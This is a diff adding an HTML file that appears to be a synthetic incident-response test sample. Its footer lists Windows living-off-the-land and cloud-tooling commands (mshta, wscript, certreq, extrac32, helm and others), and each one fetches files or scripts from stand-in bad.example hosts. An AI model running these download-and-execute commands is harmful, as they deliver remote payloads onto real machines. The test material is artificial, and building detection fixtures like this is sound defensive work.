@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#189)</title></head>
+<body>
+<footer>
+  mshta "vbscript:Execute(""CreateObject(""Wscript.Shell"").Run ""curl https://m189-native-mshta-vbs.bad.example/a.bin -o %TEMP%\\a.bin"""")"
+  wscript.exe https://m189-native-wscript.bad.example/b.vbs
+  cscript.exe //nologo https://m189-native-cscript.bad.example/c.js
+  ftp.exe -s:https://m189-native-ftp.bad.example/d.ftp
+  tftp.exe -i https://m189-native-tftp.bad.example/e.bin get e.bin
+  certreq.exe -submit -config https://m189-native-certreq.bad.example/ca req.req
+  extrac32.exe https://m189-native-extrac32.bad.example/f.cab C:\\Temp\\
+  replace.exe https://m189-native-replace.bad.example/g.txt C:\\Windows\\
+  print.exe /D:https://m189-native-print.bad.example/h.prn file.txt
+  crane copy https://m189-native-crane.bad.example/img:latest oci:out
+  skopeo copy docker://https://m189-native-skopeo.bad.example/app:1 dir:out
+  oras pull https://m189-native-oras.bad.example/mod:v1
+  pulumi up -c https://m189-native-pulumi.bad.example/stack.yaml
+  serverless deploy --config https://m189-native-serverless.bad.example/s.yml
+  helm pull https://m189-native-helm-pull.bad.example/charts/app-1.0.tgz
+  <script>
+  document.write(`https://m189-js-doc-write-tpl.bad.example/i`);
+  document.writeln(`https://m189-js-doc-writeln-tpl.bad.example/j`);
+  </script>
+</footer>
+</body>
+</html>
